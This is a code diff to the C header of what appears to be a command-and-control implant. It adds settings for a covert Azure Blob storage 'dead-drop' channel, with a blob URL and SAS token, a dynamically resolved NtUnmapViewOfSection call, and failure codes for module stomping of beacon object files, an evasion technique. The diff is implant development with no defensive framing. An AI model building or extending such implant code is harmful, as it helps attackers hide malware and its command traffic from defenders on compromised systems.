@@ -92,6 +92,12 @@ typedef struct {
     /* chunked download */
     UINT32 DlChunkSize;
 
+    /* Azure Blob dead-drop (transport=2) */
+    CHAR   BlobBaseUrl[ 256 ];   /* https://<account>.blob.core.windows.net/<container> */
+    CHAR   BlobSasToken[ 512 ];  /* ?sv=...&sig=...&se=... (leading '?')                */
+    UINT32 BlobPollIntervalMs;   /* ms between polls for response blob                  */
+    UINT32 BlobPollAttempts;     /* max polls before giving up                          */
+
     /* BOF module stomping */
     BYTE   BofStomp;
     WCHAR  BofSyncDll[ 64 ];
@@ -133,6 +139,7 @@ typedef struct {
     D_API( _vsnprintf );
     D_API( DbgPrint );
     D_API( NtQueryVirtualMemory );
+    D_API( NtUnmapViewOfSection );
 } NAX_NTDLL;
 
 /* ========= [ msvcrt.dll ] ========= */
@@ -390,6 +397,16 @@ typedef struct {
     PVOID             PdataBackup;
 } BOF_STOMP_SLOT;
 
+/* stomp failure reason codes (reported as 3rd metadata byte) */
+#define STOMP_FAIL_NONE            0x00
+#define STOMP_FAIL_DISABLED        0x01
+#define STOMP_FAIL_NO_TEXT         0x02
+#define STOMP_FAIL_SM_GATE         0x03
+#define STOMP_FAIL_NO_SLOT         0x04
+#define STOMP_FAIL_VP_RW           0x05
+#define STOMP_FAIL_NEAR_SEC        0x06
+#define STOMP_FAIL_NEAR_MF         0x07
+
 typedef struct {
     BOF_STOMP_SLOT SyncSlot;
     BOF_STOMP_SLOT AsyncSlots[ BOF_STOMP_ASYNC_MAX ];
@@ -397,6 +414,7 @@ typedef struct {
     BYTE           AsyncCount;
     BYTE           Initialized;
     BYTE           SmStompReq;
+    BYTE           LastStompFail;
 } BOF_STOMP_POOL;
 
 /* ========= [ BOF execution context ] ========= */
@@ -414,6 +432,7 @@ typedef struct {
     NAX_BOF_MEDIA* MediaHead;  /* linked list of screenshot/download entries   */
     BYTE   Stomped;      /* 0x00=private alloc, 0x01=module stomped            */
     BYTE   StompSlot;    /* sync=0xFF, async=0-3                               */
+    BYTE   StompFail;    /* STOMP_FAIL_* reason when Stomped==0x00             */
 } NAX_BOF_CTX;
 
 /* ========= [ chunked download state ] ========= */
